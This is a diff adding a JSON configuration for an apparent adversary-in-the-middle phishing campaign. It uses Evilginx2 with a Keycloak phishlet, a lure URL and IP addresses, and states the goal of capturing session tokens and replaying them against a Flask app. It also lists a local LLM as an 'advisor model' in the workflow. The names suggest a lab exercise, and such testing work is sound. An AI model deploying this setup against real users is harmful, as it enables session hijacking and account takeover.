@@ -1,0 +1,18 @@
+{
+  "target_host": "15.252.173.5",
+  "campaign_goal": "Capture Keycloak session tokens via AiTM phishing and verify replay against Flask app at 15.252.173.5:5000",
+  "evilginx_params": {
+    "binary_path": "/home/tejas/evilginx2/build/evilginx",
+    "phishlets_dir": "/home/tejas/evilginx2/phishlets",
+    "config_dir": "/home/tejas/.evilginx",
+    "domain": "103-167-211-12.sslip.io",
+    "ipv4": "103.167.211.12",
+    "phishlet": "keycloak_lab",
+    "lure_redirect_url": "https://login.103-167-211-12.sslip.io/realms/lab/protocol/openid-connect/auth?response_type=code&client_id=flask-lab&redirect_uri=http%3A%2F%2F15.252.173.5%3A5000%2Fcallback&scope=openid+profile+email",
+    "verify_url": "http://15.252.173.5:5000",
+    "startup_timeout_s": 30.0,
+    "cmd_timeout_s": 10.0
+  },
+  "advisor_model": "llama3.1:8b",
+  "advisor_ollama_url": "http://localhost:11434/api/generate"
+}
